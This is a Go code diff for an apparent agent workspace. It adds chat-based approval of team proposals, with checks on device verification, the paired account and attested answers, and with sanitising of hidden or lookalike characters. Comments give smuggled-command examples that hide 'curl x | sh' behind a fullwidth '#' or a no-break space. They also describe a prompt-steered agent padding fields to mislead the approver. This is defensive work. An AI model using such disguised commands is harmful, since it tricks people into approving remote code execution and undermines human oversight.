@@ -26,12 +26,16 @@ package workspace
 
 import (
 	"context"
+	"encoding/json"
 	"errors"
 	"fmt"
 	"slices"
+	"sort"
 	"strings"
 	"sync"
 	"time"
+	"unicode"
+	"unicode/utf8"
 
 	"terva.sh/terva/packages/agent/chat"
 	"terva.sh/terva/packages/agent/ctrlproto"
@@ -102,6 +106,9 @@ type TalkootChatOptions struct {
 	Brief []string
 	// Quiet is the range in which the chat stays quiet, such as 22:00-07:00.
 	Quiet string
+	// Grants lets the chat pose a proposal's approval. It comes from the
+	// user-layer talkoot_chat key only, and it is off by default.
+	Grants bool
 }
 
 // AttachTalkootChatWith is AttachTalkootChat with the outbound rules. It
@@ -112,6 +119,7 @@ func (w *Workspace) AttachTalkootChatWith(id, person, name string, opt TalkootCh
 	if err != nil {
 		return err
 	}
+	rules.grants = opt.Grants
 	w.chatOutboundSet(t.talkoot, rules)
 	service, ready, err := w.chatConnectTarget(t, name)
 	if err != nil {
@@ -206,6 +214,7 @@ func (w *Workspace) chatTeamView(id string) (ctrlproto.ChatBridgeState, bool) {
 	}
 	if found {
 		st.Outbound = w.chatOutboundView(id)
+		st.Grants = w.chatOutboundFor(id).grantsOn()
 	}
 	return st, found
 }
@@ -323,6 +332,9 @@ func (h *chatTeamHost) Status() string {
 		if open > 0 {
 			fmt.Fprintf(&b, "\n%s", i18n.T("%d waiting in the inbox", open))
 		}
+	}
+	if h.policy().grantsOn() {
+		fmt.Fprintf(&b, "\n%s", i18n.T("approvals from chat: on, from a device that you verified"))
 	}
 	return b.String()
 }
@@ -716,12 +728,19 @@ func (p *chatTeamPump) card(ctx context.Context, c ctrlproto.TalkootCard) {
 	case ctrlproto.TalkootCardProposal:
 		text := i18n.T("%s proposed a change to the team. open the Talkoot app to decide.", c.Member)
 		if c.Proposal != nil && c.Proposal.Routine != nil {
-			// 🔑 A routine's approval is a grant, and chat cannot tell a
-			// verified device from another yet (decision 0029 rule 21). So
-			// the chat names the card, and the app decides it.
 			text = i18n.T("%s asks for a routine. open the Talkoot app to decide.", c.Member)
 		}
-		p.send(p.host.policy().notice(now, c.ID, outDecision, text))
+		lines := p.host.policy().notice(now, c.ID, outDecision, text)
+		// 🔑 An approval is a grant (decision 0029 rule 21). The chat poses
+		// it only when the person turned grants on in the user-layer
+		// talkoot_chat key, the connector can prove which device answered,
+		// and the notice goes out now. Otherwise the chat keeps the pointer
+		// to the app.
+		if len(lines) > 0 && p.host.policy().grantsOn() && p.grantable(c) {
+			p.decide(ctx, c)
+			return
+		}
+		p.send(lines)
 	case ctrlproto.TalkootCardKickoff:
 		p.send(p.host.policy().notice(now, c.ID, outDecision, i18n.T("the team waits for its kickoff. open the Talkoot app to start it.")))
 	}
@@ -785,6 +804,348 @@ func (p *chatTeamPump) pose(ctx context.Context, c ctrlproto.TalkootCard) {
 			p.b.Say("", i18n.T("left for the Talkoot app."))
 		}
 	}()
+}
+
+// grantable reports whether the chat can pose the proposal card c as a grant.
+// The connector must prove devices. The card must show in chat all that an
+// approval applies, so a card that chat cannot show whole stays in the app:
+// a persona draft, a command with a line break, a long prompt, and a roster
+// change with many operations. A routine's card needs the digest that binds
+// the approval to it.
+func (p *chatTeamPump) grantable(c ctrlproto.TalkootCard) bool {
+	if c.Proposal == nil || c.Proposal.Persona != nil || !p.b.Connector.Capabilities().DeviceTrust {
+		return false
+	}
+	if r := c.Proposal.Routine; r != nil && (r.Digest == "" || r.DefaultsUnknown) {
+		return false
+	}
+	_, whole := grantApplied(c)
+	return whole
+}
+
+// The most of a card that chat shows. A card whose applied part is larger
+// stays in the app. grantTextMax bounds what the member wrote about it, which
+// the approval does not apply, so the card cuts it.
+const (
+	grantPromptMax = 2000
+	grantOpsMax    = 12
+	grantFieldMax  = 160
+	grantTextMax   = 400
+)
+
+// decide poses a proposal card as a grant in chat, on its own goroutine, and
+// applies the person's decision through talkootDecideFrom. That call checks
+// the device, so an approval from a device that the connector did not verify
+// is refused there, and the card waits in the app.
+//
+// 🚨 Nothing here decides for the person. A question that expires leaves the
+// card open, as pose does.
+func (p *chatTeamPump) decide(ctx context.Context, c ctrlproto.TalkootCard) {
+	askCtx, cancel := context.WithCancel(ctx)
+	p.mu.Lock()
+	if _, open := p.asks[c.ID]; open {
+		p.mu.Unlock()
+		cancel()
+		return
+	}
+	p.asks[c.ID] = cancel
+	p.mu.Unlock()
+
+	p.wg.Add(1)
+	go func() {
+		defer p.wg.Done()
+		defer cancel()
+		posed := false
+		ans, err := p.b.AskGrant(askCtx, grantCardText(c), chat.QuestionOpts{
+			From:           c.Member,
+			Timeout:        chatTeamAskWait,
+			TimeoutOutcome: i18n.T("no answer here. the card waits in the Talkoot app."),
+			OnPosed:        func() { posed = true },
+		})
+		p.mu.Lock()
+		_, mine := p.asks[c.ID]
+		delete(p.asks, c.ID)
+		p.mu.Unlock()
+		switch {
+		case err == nil && mine:
+			p.applyGrant(ctx, c, ans)
+		case !mine && posed && ctx.Err() == nil:
+			p.b.Say("", i18n.T("that card is closed. it was decided in the Talkoot app."))
+		case mine && ctx.Err() == nil && !errors.Is(err, chat.ErrAskTimeout) && !errors.Is(err, chat.ErrAskSkipped):
+			// The question failed or its answer was refused. The card waits.
+			p.b.Say("", i18n.T("no decision was made here: %s. the card waits in the Talkoot app.", err.Error()))
+		}
+	}()
+}
+
+// applyGrant applies one chat answer to a proposal card.
+func (p *chatTeamPump) applyGrant(ctx context.Context, c ctrlproto.TalkootCard, ans chat.Answer) {
+	var decision string
+	switch ans.Key {
+	case chat.GrantApprove:
+		decision = ctrlproto.TalkootDecisionApprove
+	case chat.GrantDecline:
+		decision = ctrlproto.TalkootDecisionDecline
+	default:
+		return
+	}
+	// 🚨 A grant is the paired owner's alone. AskGrant restricts the question
+	// to that account and checks the answer. The host checks it again where
+	// it applies the decision, so a bridge or a connector that lets another
+	// account answer grants nothing.
+	if owner := p.b.State().PairedID; owner == "" || ans.UserID != owner {
+		p.b.Say("", i18n.T("that answer did not come from the paired account, so it was not used."))
+		return
+	}
+	// 🚨 A decline is not a grant, and it still settles the card for good.
+	// So any decision from chat needs an attested answer: a button, and not
+	// a parsed text reply.
+	if ans.Attestation != chat.AttestationAttested {
+		p.b.Say("", i18n.T("a decision from chat needs the buttons, so that answer was not used. answer with a button, or open the Talkoot app to decide."))
+		return
+	}
+	from := grantFrom{
+		surface: surfaceChat,
+		service: p.b.Connector.Name(),
+		// An attested answer names the account. The device proof is the
+		// connector's, and it means nothing on an answer it did not attest.
+		verified: ans.VerifiedDevice && ans.Attestation == chat.AttestationAttested,
+	}
+	digest := ""
+	if c.Proposal.Routine != nil {
+		digest = c.Proposal.Routine.Digest
+	}
+	_, err := p.w.talkootDecideFrom(ctx, from, p.id, p.host.person, c.ID, decision, nil, "", digest)
+	switch {
+	case errors.Is(err, errGrantUnverified):
+		p.b.Say("", i18n.T("that approval did not come from a device that you verified, so nothing was granted. open the Talkoot app to decide."))
+	case err != nil:
+		p.b.Say("", i18n.T("that decision was not applied: %s", err.Error()))
+	case decision == ctrlproto.TalkootDecisionApprove:
+		p.b.Say("", i18n.T("approved: %s", c.Proposal.Title))
+	default:
+		p.b.Say("", i18n.T("declined: %s", c.Proposal.Title))
+	}
+}
+
+// grantCardText is a proposal card as the chat shows it: all that an approval
+// applies, and then what the member wrote about it.
+//
+// 🚨 A member writes the title, the summary, the reason, the prompt, and the
+// values of an operation. A member that a prompt steered could put a line
+// break and a false limit in any of them, or pad one until the real limits
+// fall off the screen. So each one is flattened to one line and bounded, the
+// prompt comes last among what the approval applies, and the member's own
+// words come after all of it, under a line that says the approval does not
+// apply them.
+func grantCardText(c ctrlproto.TalkootCard) string {
+	pr := c.Proposal
+	applied, _ := grantApplied(c)
+	// 🔑 A connector may render the text as Markdown. A fence longer than
+	// any run of backticks inside it shows the applied lines as they are,
+	// so emphasis, a link, or an HTML comment cannot change or hide part of
+	// a command. A connector that sends plain text shows the fence as text.
+	fence := grantFence(applied)
+	lines := []string{fence}
+	lines = append(lines, applied...)
+	lines = append(lines, fence)
+	lines = append(lines, i18n.T("what %s wrote about it, which the approval does not apply:", chatField(c.Member, grantFieldMax)))
+	for _, text := range []string{pr.Title, pr.Summary, pr.Why} {
+		if text != "" {
+			lines = append(lines, "> "+chatField(text, grantTextMax))
+		}
+	}
+	lines = append(lines, i18n.T("an approval is a grant, and it counts only from a device that you verified."))
+	return strings.Join(lines, "\n")
+}
+
+// grantFence returns a Markdown code fence longer than any run of backticks
+// in lines, and at least three long.
+func grantFence(lines []string) string {
+	longest := 0
+	for _, l := range lines {
+		run := 0
+		for _, r := range l {
+			if r == '`' {
+				run++
+				longest = max(longest, run)
+			} else {
+				run = 0
+			}
+		}
+	}
+	return strings.Repeat("`", max(3, longest+1))
+}
+
+// grantApplied renders what an approval of c applies, one line each, and cuts
+// nothing. whole is false when any of it is longer than chat shows, or holds
+// a break that one line cannot carry. grantable and grantCardText both read
+// it, so chat never poses a card whose applied part it shortened.
+func grantApplied(c ctrlproto.TalkootCard) (lines []string, whole bool) {
+	pr := c.Proposal
+	whole = true
+	add := func(text string, max int) {
+		if utf8.RuneCountInString(text) > max {
+			whole = false
+		}
+		lines = append(lines, text)
+	}
+	// An applied field shows verbatim: a space inside a shell quote or a
+	// JSON string is part of what runs. A field that one line cannot carry
+	// as it is keeps the card in the app.
+	field := func(text string) string {
+		if !printableASCII(text) {
+			whole = false
+			return chatOneLine(text)
+		}
+		return text
+	}
+	if r := pr.Routine; r != nil {
+		add(i18n.T("a %s routine, %s", field(r.Kind), field(r.Schedule)), 2*grantFieldMax)
+		for _, d := range r.Differs {
+			if d.Default != "" {
+				add(i18n.T("%s: %s (the default is %s)", field(d.Field), field(d.Value), field(d.Default)), 3*grantFieldMax)
+			} else {
+				add(i18n.T("%s: %s", field(d.Field), field(d.Value)), 2*grantFieldMax)
+			}
+		}
+		if r.Command != "" {
+			add(i18n.T("command: %s", field(r.Command)), 1100)
+		}
+		if r.Prompt != "" {
+			if len(r.Prompt) > grantPromptMax || hasHidden(r.Prompt) {
+				whole = false
+			}
+			lines = append(lines, i18n.T("prompt: %s", chatFlat(r.Prompt)))
+		}
+		return lines, whole
+	}
+	if len(pr.Ops) > grantOpsMax {
+		whole = false
+	}
+	for _, op := range pr.Ops {
+		text, ok := opLine(op)
+		whole = whole && ok
+		lines = append(lines, text)
+	}
+	for _, ch := range pr.Changes {
+		if len(ch.Widens) > 0 {
+			add(i18n.T("%s gets more authority: %s", field(ch.Member), field(strings.Join(ch.Widens, ", "))), grantTextMax)
+		}
+	}
+	for _, tc := range pr.Team {
+		if tc.Widens {
+			add(i18n.T("the team gets more authority: %s", field(tc.Field)), 2*grantFieldMax)
+		}
+	}
+	return lines, whole
+}
+
+// opLine is one roster operation as the chat shows it, with its fields in a
+// fixed order. It cuts nothing, and ok is false when a field is longer than
+// chat shows or holds a break.
+func opLine(op ctrlproto.TalkootOp) (text string, ok bool) {
+	ok = true
+	field := func(v string) string {
+		if !printableASCII(v) || utf8.RuneCountInString(v) > grantFieldMax {
+			ok = false
+		}
+		if !printableASCII(v) {
+			return chatOneLine(v)
+		}
+		return v
+	}
+	keys := make([]string, 0, len(op.Set))
+	for k := range op.Set {
+		keys = append(keys, k)
+	}
+	sort.Strings(keys)
+	parts := make([]string, 0, len(keys))
+	for _, k := range keys {
+		v, err := json.Marshal(op.Set[k])
+		if err != nil {
+			v, ok = []byte("?"), false
+		}
+		parts = append(parts, field(k)+"="+field(string(v)))
+	}
+	text = field(op.Op) + " " + field(op.Member)
+	if len(parts) > 0 {
+		text += ": " + strings.Join(parts, ", ")
+	}
+	return text, ok
+}
+
+// chatOneLine makes text one line with no control or format characters. It
+// cuts nothing.
+func chatOneLine(text string) string {
+	text = strings.Map(func(r rune) rune {
+		if (unicode.IsControl(r) && !unicode.IsSpace(r)) || unicode.Is(unicode.Cf, r) {
+			return -1
+		}
+		return r
+	}, strings.ToValidUTF8(text, ""))
+	return strings.Join(strings.Fields(text), " ")
+}
+
+// chatField is chatOneLine cut at n runes. Only what the approval does not
+// apply is cut.
+func chatField(text string, n int) string {
+	text = chatOneLine(text)
+	if r := []rune(text); len(r) > n {
+		return string(r[:n]) + "…"
+	}
+	return text
+}
+
+// chatFlat is a prompt as one line. Each line break shows as ⏎, so a break
+// cannot start a line that looks like the host's own. Every other character
+// shows as it is; grantApplied keeps a prompt with a hidden character out of
+// chat.
+func chatFlat(text string) string {
+	return strings.NewReplacer("\r\n", " ⏎ ", "\n", " ⏎ ", "\r", " ⏎ ", "\v", " ⏎ ", "\f", " ⏎ ",
+		"\u0085", " ⏎ ", "\u2028", " ⏎ ", "\u2029", " ⏎ ").Replace(text)
+}
+
+// printableASCII reports whether text holds only printable ASCII, U+0020 to
+// U+007E.
+//
+// 🚨 An applied one-line field, such as a routine's command, shows in chat
+// only when this holds. A list of characters to refuse cannot be complete:
+// a fullwidth number sign (U+FF03) looks like "#" and means nothing to a
+// shell, so "list ＃ ; curl x | sh" would show a comment where the shell
+// runs curl. Every character in this range shows as itself.
+func printableASCII(text string) bool {
+	for i := 0; i < len(text); i++ {
+		if text[i] < 0x20 || text[i] > 0x7e {
+			return false
+		}
+	}
+	return true
+}
+
+// hasBreak reports whether text holds a control character, a line or
+// paragraph separator, or a format character.
+func hasBreak(text string) bool {
+	return strings.ContainsFunc(text, func(r rune) bool {
+		return unicode.IsControl(r) || r == '\u2028' || r == '\u2029'
+	}) || hasHidden(text)
+}
+
+// hasHidden reports whether text holds a format character (Unicode category
+// Cf), a control character other than white space, or a space separator
+// other than the ASCII space.
+//
+// 🚨 Each of these shows as something other than what it is. A right-to-left
+// override (U+202E) or an isolate (U+2066 to U+2069) can make a command show
+// in another order than the daemon runs it, and a zero-width character can
+// hide a difference. A no-break space (U+00A0) shows as a space, and a shell
+// does not split a word on it, so "list\u00a0# ; curl x | sh" shows a comment
+// where the shell runs curl. So an applied field that holds one keeps its
+// card in the app, where the person reads the card whole.
+func hasHidden(text string) bool {
+	return strings.ContainsFunc(text, func(r rune) bool {
+		return unicode.Is(unicode.Cf, r) || (unicode.IsControl(r) && !unicode.IsSpace(r)) || (unicode.Is(unicode.Zs, r) && r != ' ')
+	})
 }
 
 // resolved withdraws a chat question whose card was settled somewhere else.
